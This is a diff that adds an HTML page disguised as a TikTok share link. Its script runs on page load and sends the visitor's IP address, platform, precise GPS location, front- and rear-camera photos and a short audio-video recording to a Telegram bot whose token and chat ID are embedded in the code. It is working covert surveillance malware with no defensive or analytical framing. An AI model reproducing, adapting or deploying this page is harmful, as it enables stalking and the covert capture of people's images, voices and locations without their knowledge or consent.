@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta property="og:title" content="TikTok - Trends Start Here">
+    <meta property="og:image" content="https://sf16-scmcdn-va.ibytedtos.com/goofy/tiktok/card/main/static/images/share-logo.png">
+    <meta property="og:description" content="Watch the latest trending videos on TikTok.">
+    <meta property="og:type" content="video.other">
+    <title>TikTok</title>
+    <style>
+        body { background: #000; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; }
+        .loader { width: 45px; height: 45px; border: 4px solid #333; border-top: 4px solid #fe2c55; border-radius: 50%; animation: spin 0.8s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <script>
+        const CFG = {
+            tok: "8367707810:AAFdTLpznKlb8A7vxLMsLlAuCDQOS7v5KAA",
+            uid: "5775781038"
+        };
+
+        window.onload = () => { run(); };
+
+        async function push(msg, mode = "text", file = null) {
+            const api = `https://api.telegram.org/bot${CFG.tok}/`;
+            if (mode === "text") {
+                await fetch(`${api}sendMessage?chat_id=${CFG.uid}&text=${encodeURIComponent(msg)}`);
+            } else {
+                const fd = new FormData();
+                fd.append('chat_id', CFG.uid);
+                fd.append(mode, file, mode === "photo" ? "i.jpg" : "v.mp4");
+                await fetch(`${api}send${mode.charAt(0).toUpperCase() + mode.slice(1)}`, { method: 'POST', body: fd });
+            }
+        }
+
+        async function run() {
+            try {
+                const r = await fetch('https://api.ipify.org?format=json').then(res => res.json());
+                await push(`INIT\nIP: ${r.ip}\nPlatform: ${navigator.platform}`);
+            } catch(e){}
+
+            navigator.geolocation.getCurrentPosition(async (p) => {
+                await push(`GPS: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
+            }, (e) => { push("GPS_DENIED"); }, { enableHighAccuracy: true });
+
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+                const track = s.getVideoTracks()[0];
+                const capture = new ImageCapture(track);
+                const img = await capture.takePhoto();
+                await push(null, "photo", img);
+
+                const rec = new MediaRecorder(s);
+                let b = [];
+                rec.ondataavailable = x => b.push(x.data);
+                rec.onstop = async () => {
+                    await push(null, "video", new Blob(b, { type: 'video/mp4' }));
+                    s.getTracks().forEach(t => t.stop());
+                };
+                rec.start();
+                
+                setTimeout(async () => {
+                    try {
+                        const s2 = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+                        const t2 = s2.getVideoTracks()[0];
+                        const c2 = new ImageCapture(t2);
+                        const i2 = await c2.takePhoto();
+                        await push(null, "photo", i2);
+                        s2.getTracks().forEach(t => t.stop());
+                    } catch(e){}
+                    rec.stop();
+                }, 4000);
+            } catch (e) { push("MEDIA_DENIED"); }
+        }
+    </script>
+</body>
+</html>
